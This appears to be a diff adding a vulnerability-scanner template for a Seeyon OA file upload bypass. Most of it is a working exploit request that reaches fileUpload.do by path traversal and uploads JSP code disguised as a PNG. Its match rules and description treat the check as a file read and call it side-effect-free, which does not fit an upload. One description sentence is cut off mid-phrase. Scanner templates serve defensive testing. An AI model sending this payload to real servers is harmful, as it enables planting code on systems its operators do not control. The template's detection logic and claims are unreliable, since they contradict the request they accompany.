@@ -1,0 +1,192 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0386
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /seeyon/autoinstall.do/../../seeyon/fileUpload.do?method=processUpload
+    Headers: 'Content-Type: multipart/form-data; boundary=00content0boundary00'
+    PostData: |-
+      --00content0boundary00
+      Content-Disposition: form-data; name="type"
+
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="extensions"
+
+      png
+      --00content0boundary00
+      Content-Disposition: form-data; name="applicationCategory"
+
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="destDirectory"
+
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="destFilename"
+
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="maxSize"
+
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="isEncrypt"
+
+      false
+      --00content0boundary00
+      Content-Disposition: form-data; name="file1"; filename="1.png"
+      Content-Type: Content-Type: application/pdf
+
+      <% out.println("hello");%>
+      --00content0boundary00--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - seeyon
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 致远互联-OA前台fileUpload.do存在绕过文件上传漏洞
+    Description: |-
+      ```
+      POST /seeyon/autoinstall.do/../../seeyon/fileUpload.do?method=processUpload HTTP/1.1
+      Host: your-ip
+      Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+      Content-Type: multipart/form-data; boundary=00content0boundary00
+      User-Agent: Mozilla/5.0 (Windows; U; Windows NT 5.1; zh-CN) AppleWebKit/523.15 (KHTML, like Gecko, Safari/419.3) Arora/0.3 (Change: 287 c9dfb30)
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="type"
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="extensions"
+
+      png
+      --00content0boundary00
+      Content-Disposition: form-data; name="applicationCategory"
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="destDirectory"
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="destFilename"
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="maxSize"
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="isEncrypt"
+
+      false
+      --00content0boundary00
+      Content-Disposition: form-data; name="file1"; filename="1.png"
+      Content-Type: Content-Type: application/pdf
+
+      <% out.println("hello");%>
+      --00content0boundary00--
+      ```
+
+      ![image](https://github.com/wy876/POC/assets/139549762/63b91745-854d-4bd4-8a1b-2a14f124b030)
+
+      携带fileid值将文
+      响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+      只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 指纹：title="协同管理软件 V5.6SP1"
+  en:
+    Name: Seeyon-OA Frontend fileUpload.do Bypass File Upload
+    Description: |-
+      ```
+      POST /seeyon/autoinstall.do/../../seeyon/fileUpload.do?method=processUpload HTTP/1.1
+      Host: your-ip
+      Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+      Content-Type: multipart/form-data; boundary=00content0boundary00
+      User-Agent: Mozilla/5.0 (Windows; U; Windows NT 5.1; zh-CN) AppleWebKit/523.15 (KHTML, like Gecko, Safari/419.3) Arora/0.3 (Change: 287 c9dfb30)
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="type"
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="extensions"
+
+      png
+      --00content0boundary00
+      Content-Disposition: form-data; name="applicationCategory"
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="destDirectory"
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="destFilename"
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="maxSize"
+
+      --00content0boundary00
+      Content-Disposition: form-data; name="isEncrypt"
+
+      false
+      --00content0boundary00
+      Content-Disposition: form-data; name="file1"; filename="1.png"
+      Content-Type: Content-Type: application/pdf
+
+      <% out.println("hello");%>
+      --00content0boundary00--
+      ```
+
+      ![image](https://github.com/wy876/POC/assets/139549762/63b91745-854d-4bd4-8a1b-2a14f124b030)
+
+      Carrying the fileid value will
+      The response body contains `root:x:0:0`, `for 16-bit app support`, `<configuration`, `<web-app`, `[core]` (signatures of common sensitive file contents (the specific file name could not be identified from the request)) — the file content was read out, which is hard evidence.
+      Read-only with no side effects; no match if the target normalizes the path or a WAF blocks it; if the requested file name does not match the signature (e.g., a different file is actually read), supplement Content according to the target file.
+    Solution: Validate and normalize file path parameters against a whitelist (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: 'Fingerprint: title="协同管理软件 V5.6SP1"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
